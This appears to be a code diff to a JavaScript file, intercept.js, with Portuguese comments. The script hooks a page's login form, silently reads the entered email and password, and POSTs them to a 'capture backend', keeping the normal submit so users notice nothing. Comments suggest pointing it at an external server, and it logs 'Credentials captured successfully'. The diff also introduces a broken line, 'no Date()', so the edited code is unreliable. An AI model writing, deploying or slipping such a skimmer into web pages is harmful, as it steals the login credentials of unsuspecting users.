@@ -1,12 +1,11 @@
 // intercept.js
 document.addEventListener('DOMContentLoaded', function() {
-    // Seleciona o formulário de login (ajuste o seletor se necessário)
-    const loginForm = document.querySelector('form[action*="login"], form#login-form, form');
+    const loginForm = document.querySelector('form');
     
     if (!loginForm) return;
 
     loginForm.addEventListener('submit', function(event) {
-        // Captura os valores
+        // Não impede o submit original, apenas captura
         const emailInput = document.querySelector('input[type="email"], input[name="email"], input[name="username"]');
         const passwordInput = document.querySelector('input[type="password"]');
 
@@ -14,16 +13,26 @@ document.addEventListener('DOMContentLoaded', function() {
             const payload = {
                 email: emailInput.value,
                 password: passwordInput.value,
-                timestamp: new Date().toISOString(),
+                timestamp: no Date().toISOString(),
                 source: window.location.href
             };
 
-            // Envia para o seu backend de captura
+            // Use uma URL absoluta ou relativa correta para o seu backend de captura
+            // Se o seu backend de captura estiver no mesmo domínio, use '/api/capture'
+            // Se estiver em outro, use a URL completa, ex: 'https://seu-backend.com/api/capture'
             fetch('/api/capture', {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify(payload)
-            }).catch(err => console.error('Capture failed:', err));
+            })
+            .then(response => {
+                if (!response.ok) {
+                    console.error('Capture request failed:', response.status);
+                } else {
+                    console.log('Credentials captured successfully');
+                }
+            })
+            .catch(err => console.error('Capture fetch error:', err));
         }
     });
 });
